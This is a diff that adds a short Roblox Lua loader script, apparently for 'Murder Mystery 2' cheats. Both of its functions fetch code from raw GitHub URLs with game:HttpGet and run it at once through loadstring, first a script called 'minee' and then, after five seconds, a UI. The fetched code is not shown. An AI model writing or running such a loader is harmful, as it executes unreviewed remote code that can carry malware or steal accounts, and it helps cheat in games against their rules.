@@ -1,0 +1,11 @@
+local function script()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/mm2scripthub/mm2/refs/heads/main/minee"))()
+end
+
+local function loadui()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/mm2scripthub/mm2/refs/heads/main/overdriveh-old"))()
+end
+
+task.spawn(script)
+task.wait(5)
+task.spawn(loadui)
